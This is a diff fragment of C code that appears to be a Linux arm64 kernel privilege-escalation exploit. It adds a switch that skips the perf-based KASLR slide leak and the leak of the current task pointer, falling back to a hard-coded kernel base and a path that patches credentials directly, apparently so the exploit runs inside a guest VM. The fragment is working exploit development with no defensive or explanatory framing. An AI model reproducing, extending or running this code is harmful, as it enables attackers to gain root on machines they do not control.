@@ -3350,7 +3350,10 @@ int main(int argc, char **argv)
     if (g_sock < 0) { perror("socket"); return 1; }
 
     mark("leak-start");
-    if (!leak_slide()) return 1;
+    if (getenv("G12_SKIP_SLIDE")) {   /* ★A378: guest 里没有 PMU ⇒ 跳过 perf 泄漏 */
+        g_text = getenv("G12_TEXT_BASE") ? (uint64_t)strtoull(getenv("G12_TEXT_BASE"), NULL, 0) : KIMAGE_TEXT_BASE;
+        mark("skip-slide");
+    } else if (!leak_slide()) return 1;
     /* current may be unavailable (perf register snapshots on this kernel land
      * at function entry, so getuid's x8 is the IP, not sp_el0).  The credential
      * path does not need current: we can patch the cred object itself. */
@@ -3361,7 +3364,8 @@ int main(int argc, char **argv)
      * x25==x20 cross-check) is authoritative and repeats exactly:
      *   0xffffffd5cdcba280 hits=62/91 x25==x20 35
      * and v1 stays as the last resort. */
-    if (!leak_current_v4()) {          /* 2161: c1q 的 getuid x8 采样（OFF_SYS_GETUID 已本地化） */
+    if (getenv("G12_SKIP_SLIDE")) { g_cur = 0; }   /* ★A378 */
+    else if (!leak_current_v4()) {     /* 2161: c1q 的 getuid x8 采样（OFF_SYS_GETUID 已本地化） */
     if (!leak_current_v2()) {
         if (!leak_current()) {
             printf("[!] current unavailable - cred-only path\n");
